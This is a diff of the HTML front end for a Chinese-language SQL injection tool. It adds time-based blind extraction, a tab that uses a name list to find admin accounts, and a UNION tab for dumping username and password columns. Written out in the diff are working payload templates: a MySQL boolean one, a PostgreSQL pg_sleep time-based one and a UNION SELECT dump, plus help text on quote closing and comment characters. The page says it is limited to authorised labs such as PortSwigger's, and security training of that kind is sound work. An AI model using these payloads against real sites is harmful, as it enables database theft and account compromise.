@@ -6,14 +6,24 @@
 <header class="page-header">
   <div>
     <div class="hero-eyebrow">模块二 · 注入利用</div>
-    <h1>Cookie 布尔盲注提取</h1>
+    <h1>Cookie 盲注提取</h1>
     <p class="muted-text">
-      注入点当前固定为 <strong>Cookie</strong>（URL 参数与请求头暂不支持）；按二分法逐字符猜解（约 <code>log₂(字符集) × 长度</code> 次请求），结果只保存于当前进程内存、不写入磁盘或历史存档，仅限授权靶场、SRC 范围与自建环境。
+      支持布尔与时间两种判据；注入点当前固定为 <strong>Cookie</strong>（URL 参数与请求头暂不支持）；按二分法逐字符猜解（约 <code>log₂(字符集) × 长度</code> 次请求），结果只保存于当前进程内存、不写入磁盘或历史存档，仅限授权靶场、SRC 范围与自建环境。
     </p>
   </div>
 </header>
 
 <section class="panel">
+  <div class="tab-bar" role="tablist" aria-label="任务类型">
+    <button type="button" class="tab-btn active" data-task="blind" role="tab" aria-selected="true">
+      盲注提取
+    </button>
+    <button type="button" class="tab-btn" data-task="names" role="tab" aria-selected="false">
+      管理员定位
+    </button>
+  </div>
+
+  <div id="task-blind" class="tab-pane active">
   <h2>目标配置</h2>
 
   <div class="field-group">
@@ -46,15 +56,75 @@
     <p class="muted-text">从 F12 复制整条 Cookie，在要注入的位置点一下再点右上角「插入 <code>{payload}</code>」（也可手动填写）。</p>
   </div>
 
-  <div class="form-grid form-grid-2">
-    <div class="field-group">
-      <label class="label-with-tip" for="success-flag">
-        <span>成功判定文本</span>
+  <div class="field-group">
+    <div class="result-output-head">
+      <label class="label-with-tip" for="payload-template">
+        <span>payload 模板（用 {condition} 表示注入条件）</span>
         <span class="help-tip" tabindex="0"
-          data-tip="干啥的：SQL 条件为「真」时页面上必须出现的文字。程序对每次请求检查这段文本，出现算真、不出现算假。&#10;怎么调：PortSwigger 靶场默认是 Welcome back；换站点时先在浏览器里手动构造一次真/假两种请求，找出稳定的页面差异。">?</span>
+          data-tip="干啥的：这一段决定 SQL 长什么样，程序会把 SQL 条件替换到 {condition} 的位置。&#10;怎么调：MySQL 布尔用 ' AND ({condition})--;；PostgreSQL 时间盲注用 '||(SELECT CASE WHEN ({condition}) THEN pg_sleep({sleep}) ELSE pg_sleep(0) END)-- 。&#10;{sleep} 会被替换成下面「sleep 秒数」的值。">?</span>
       </label>
-      <input id="success-flag" type="text" autocomplete="off" value="Welcome back">
     </div>
+    <textarea
+      id="payload-template"
+      rows="2"
+      placeholder="' AND ({condition})--;"
+    ></textarea>
+    <p class="muted-text">条件会替换到 <code>{condition}</code> 的位置，不同数据库写法不同，可用预设：</p>
+    <div class="action-buttons">
+      <button class="btn btn-secondary btn-mini" id="preset-mysql" type="button">MySQL 布尔</button>
+      <button class="btn btn-secondary btn-mini" id="preset-pgsql-time" type="button">PostgreSQL 时间</button>
+    </div>
+  </div>
+
+  <div class="field-group">
+    <span class="label-with-tip">
+      <span>判据类型</span>
+      <span class="help-tip" tabindex="0"
+        data-tip="干啥的：决定每次请求怎么判断「真/假」。&#10;布尔：页面里出现指定文本算真；&#10;时间：响应耗时超过「基线 + sleep×系数」算真。">?</span>
+    </span>
+    <div class="tab-bar" role="tablist" aria-label="判据类型">
+      <button type="button" class="tab-btn active" data-mode="boolean" role="tab" aria-selected="true">
+        布尔判据（看页面文本）
+      </button>
+      <button type="button" class="tab-btn" data-mode="time" role="tab" aria-selected="false">
+        时间判据（看响应耗时）
+      </button>
+    </div>
+
+    <div id="mode-boolean" class="tab-pane active">
+      <div class="field-group">
+        <label class="label-with-tip" for="success-flag">
+          <span>成功判定文本</span>
+          <span class="help-tip" tabindex="0"
+            data-tip="干啥的：SQL 条件为「真」时页面上必须出现的文字。程序对每次请求检查这段文本，出现算真、不出现算假。&#10;怎么调：PortSwigger 靶场默认是 Welcome back；换站点时先在浏览器里手动构造一次真/假两种请求，找出稳定的页面差异。">?</span>
+        </label>
+        <input id="success-flag" type="text" autocomplete="off" value="Welcome back">
+      </div>
+    </div>
+
+    <div id="mode-time" class="tab-pane">
+      <div class="form-grid form-grid-2">
+        <div class="field-group">
+          <label class="label-with-tip" for="sleep-seconds">
+            <span>sleep 秒数</span>
+            <span class="help-tip" tabindex="0"
+              data-tip="干啥的：payload 模板里写 {sleep} 的话会替换成这个值。&#10;怎么调：网络好填 2；网络抖就调大到 3～4，信号要强于噪声。">?</span>
+          </label>
+          <input id="sleep-seconds" type="number" value="2" min="0.2" max="30" step="0.1">
+        </div>
+        <div class="field-group">
+          <label class="label-with-tip" for="time-threshold">
+            <span>判定阈值系数</span>
+            <span class="help-tip help-tip-right" tabindex="0"
+              data-tip="干啥的：时间判据的门槛 = 基线 + sleep × 这个系数。&#10;怎么调：默认 0.6；误判成真就调大，漏判就调小，0.5～0.7 一般都行。">?</span>
+          </label>
+          <input id="time-threshold" type="number" value="0.6" min="0.2" max="1.5" step="0.1">
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="form-grid form-grid-2">
     <div class="field-group">
       <label class="label-with-tip" for="table">
         <span>表名</span>
@@ -82,24 +152,8 @@
   </div>
 
   <details class="advanced-block">
-    <summary class="advanced-summary">高级参数：闭合符 / 注释符 / 限速 / 代理</summary>
+    <summary class="advanced-summary">高级参数：限速 / 代理</summary>
     <div class="form-grid">
-      <div class="field-group">
-        <label class="label-with-tip" for="quote">
-          <span>闭合符</span>
-          <span class="help-tip" tabindex="0"
-            data-tip="干啥的：把目标 SQL 里原有的引号闭掉，让后面的 AND 能接着执行。&#10;怎么调：字符串型注入填单引号 '；数字型注入留空；原语句被括号包着的填 ') 。">?</span>
-        </label>
-        <input id="quote" type="text" autocomplete="off" value="'" placeholder="单引号 / 留空(数字型) / ') ">
-      </div>
-      <div class="field-group">
-        <label class="label-with-tip" for="comment">
-          <span>注释符</span>
-          <span class="help-tip" tabindex="0"
-            data-tip="干啥的：把 SQL 语句后面多余的部分注释掉，避免语法错误。&#10;怎么调：MySQL 用 --; 或 #；PostgreSQL / Oracle 用 -- 。⚠ 模板里如果已经有分号，会出现 --;; ，不影响功能。">?</span>
-        </label>
-        <input id="comment" type="text" autocomplete="off" value="--;" placeholder="--; 或 -- 或 #">
-      </div>
       <div class="field-group">
         <label class="label-with-tip" for="max-length">
           <span>长度上限</span>
@@ -167,9 +221,187 @@
   </div>
 
   <div class="alert-error hidden" id="error-box"></div>
+  </div><!-- /task-blind -->
+
+  <div id="task-names" class="tab-pane">
+    <h2>管理员定位</h2>
+    <p class="muted-text">有盲注时用名单判定逐个问，无盲注时用 UNION 一次拖出来。</p>
+
+    <div class="tab-bar" role="tablist" aria-label="管理员定位方式">
+      <button type="button" class="tab-btn active" data-nsub="names" role="tab" aria-selected="true">
+        名单判定（有盲注）
+      </button>
+      <button type="button" class="tab-btn" data-nsub="union" role="tab" aria-selected="false">
+        UNION 拖库（无盲注）
+      </button>
+    </div>
+
+    <div id="nsub-names" class="tab-pane active">
+    <div class="field-group">
+      <label class="label-with-tip" for="n-url">
+        <span>目标 URL</span>
+        <span class="help-tip" tabindex="0"
+          data-tip="和盲注一样：填带注入点的页面地址，URL 本身不用带 payload。">?</span>
+      </label>
+      <input id="n-url" type="text" autocomplete="off" placeholder="https://xxxx.web-security-academy.net/filter?category=Gifts">
+    </div>
+
+    <div class="field-group">
+      <label class="label-with-tip" for="n-cookie-template">
+        <span>Cookie 模板（在注入位置写 {payload}）</span>
+        <span class="help-tip" tabindex="0"
+          data-tip="整条 Cookie 粘进来，在要注入的值后面写 {payload}。中文名会自动 URL 编码。">?</span>
+      </label>
+      <textarea id="n-cookie-template" rows="2" placeholder="TrackingId=abc123{payload}; session=xyz"></textarea>
+    </div>
+
+    <div class="field-group">
+      <label class="label-with-tip" for="n-payload-template">
+        <span>payload 模板（用 {condition} 表示注入条件）</span>
+        <span class="help-tip" tabindex="0"
+          data-tip="和盲注一样：MySQL 用 ' AND ({condition})--;；PostgreSQL 时间用 '||(SELECT CASE WHEN ({condition}) THEN pg_sleep({sleep}) ELSE pg_sleep(0) END)-- 。">?</span>
+      </label>
+      <textarea id="n-payload-template" rows="2">' AND ({condition})--;</textarea>
+    </div>
+
+    <div class="field-group">
+      <label class="label-with-tip" for="n-condition-template">
+        <span>管理员判定条件（用 {name} 表示名字）</span>
+        <span class="help-tip" tabindex="0"
+          data-tip="程序把 {name} 换成名单里的每个名字，拼成一条 SQL 条件。&#10;例如 (SELECT COUNT(*) FROM users WHERE username='{name}' AND role='admin')>0；有 is_admin 列就改成 is_admin=1。">?</span>
+      </label>
+      <textarea id="n-condition-template" rows="2">(SELECT COUNT(*) FROM users WHERE username='{name}' AND role='admin')>0</textarea>
+    </div>
+
+    <div class="field-group">
+      <span class="label-with-tip">
+        <span>判据类型</span>
+        <span class="help-tip" tabindex="0"
+          data-tip="布尔：看页面里有没有成功文本；时间：看响应耗时。">?</span>
+      </span>
+      <div class="tab-bar" role="tablist" aria-label="名单判据类型">
+        <button type="button" class="tab-btn active" data-nmode="boolean" role="tab" aria-selected="true">
+          布尔判据
+        </button>
+        <button type="button" class="tab-btn" data-nmode="time" role="tab" aria-selected="false">
+          时间判据
+        </button>
+      </div>
+      <div id="n-mode-boolean" class="tab-pane active">
+        <div class="field-group">
+          <label class="label-with-tip" for="n-success-flag">
+            <span>成功判定文本</span>
+            <span class="help-tip" tabindex="0"
+              data-tip="条件为真时页面上会出现的文字，比如 Welcome back。">?</span>
+          </label>
+          <input id="n-success-flag" type="text" autocomplete="off" value="Welcome back">
+        </div>
+      </div>
+      <div id="n-mode-time" class="tab-pane">
+        <div class="form-grid form-grid-2">
+          <div class="field-group">
+            <label for="n-sleep-seconds">sleep 秒数</label>
+            <input id="n-sleep-seconds" type="number" value="2" min="0.2" max="30" step="0.1">
+          </div>
+          <div class="field-group">
+            <label for="n-time-threshold">判定阈值系数</label>
+            <input id="n-time-threshold" type="number" value="0.6" min="0.2" max="1.5" step="0.1">
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div class="field-group">
+      <label class="label-with-tip" for="n-html-paste">
+        <span>从响应包提取名单（可选）</span>
+        <span class="help-tip" tabindex="0"
+          data-tip="把员工列表页或 UNION 响应的整段 HTML 贴进来，点「提取名单」会把表格、链接、列表里的文字抓出来，填到下面的名单框。">?</span>
+      </label>
+      <textarea id="n-html-paste" rows="5" placeholder="把 F12 里响应包的 HTML 整段贴进来"></textarea>
+      <div class="form-grid form-grid-2">
+        <div class="field-group">
+          <label class="label-with-tip" for="n-extract-column">
+            <span>取表格第几列</span>
+            <span class="help-tip" tabindex="0"
+              data-tip="干啥的：员工表通常第一列就是名字，填 1 就只取每行的第一格。&#10;怎么调：0 = 自动（抓所有文本，会带噪音）；填 1、2 这种数字就只取对应列。">?</span>
+          </label>
+          <input id="n-extract-column" type="number" value="0" min="0" max="20">
+        </div>
+      </div>
+      <div class="action-buttons">
+        <button class="btn btn-secondary btn-mini" id="n-extract-btn" type="button">提取名单</button>
+      </div>
+    </div>
+
+    <div class="field-group">
+      <label class="label-with-tip" for="n-names-text">
+        <span>用户名名单（每行一个）</span>
+        <span class="help-tip" tabindex="0"
+          data-tip="从员工表、通讯录或别处拿到的用户名，一行一个。中文名会 URL 编码后再发请求。">?</span>
+      </label>
+      <textarea id="n-names-text" rows="8" placeholder="张三&#10;李四&#10;王五"></textarea>
+    </div>
+
+    <div class="action-buttons">
+      <button class="btn btn-primary" id="n-start-btn" type="button">开始判定</button>
+      <button class="btn btn-danger-outline" id="n-stop-btn" type="button" disabled>停止</button>
+    </div>
+
+    <div class="alert-error hidden" id="n-error-box"></div>
+
+    <div id="n-progress" class="hidden">
+      <h3>判定进度</h3>
+      <p class="muted-text" id="n-progress-text">—</p>
+      <h3>命中结果</h3>
+      <div id="n-hits" class="muted-text">—</div>
+    </div>
+    </div><!-- /nsub-names -->
+
+    <div id="nsub-union" class="tab-pane">
+      <div class="field-group">
+        <label class="label-with-tip" for="u-url-template">
+          <span>URL 模板（用 {payload} 表示注入点）</span>
+          <span class="help-tip" tabindex="0"
+            data-tip="在 URL 的注入位置写 {payload}，程序会替换成 UNION 语句。&#10;例如 http://target/filter?category=Gifts{payload}">?</span>
+        </label>
+        <input id="u-url-template" type="text" autocomplete="off" placeholder="http://target/filter?category=Gifts{payload}">
+      </div>
+
+      <div class="form-grid form-grid-2">
+        <div class="field-group">
+          <label for="u-table">表名</label>
+          <input id="u-table" type="text" value="users">
+        </div>
+        <div class="field-group">
+          <label for="u-fields">要拖的列</label>
+          <input id="u-fields" type="text" value="username,password">
+        </div>
+      </div>
+
+      <div class="field-group">
+        <label class="label-with-tip" for="u-payload-template">
+          <span>payload 模板（用 {fields} 和 {table}）</span>
+          <span class="help-tip" tabindex="0"
+            data-tip="程序把 {fields} 和 {table} 替换进模板，再拼到 URL 的 {payload} 位置。">?</span>
+        </label>
+        <textarea id="u-payload-template" rows="2">' UNION SELECT {fields} FROM {table}--</textarea>
+      </div>
+
+      <div class="action-buttons">
+        <button class="btn btn-primary" id="u-start-btn" type="button">开始拖库</button>
+      </div>
+
+      <div class="alert-error hidden" id="u-error-box"></div>
+
+      <div id="u-result" class="hidden">
+        <h3>拖出来的数据</h3>
+        <div id="u-table-wrap" class="muted-text">—</div>
+      </div>
+    </div>
+  </div>
 </section>
 
-<section class="panel">
+<section class="panel" id="progress-panel">
   <h2>提取进度</h2>
   <div class="kpi-grid">
     <div class="kpi-card">
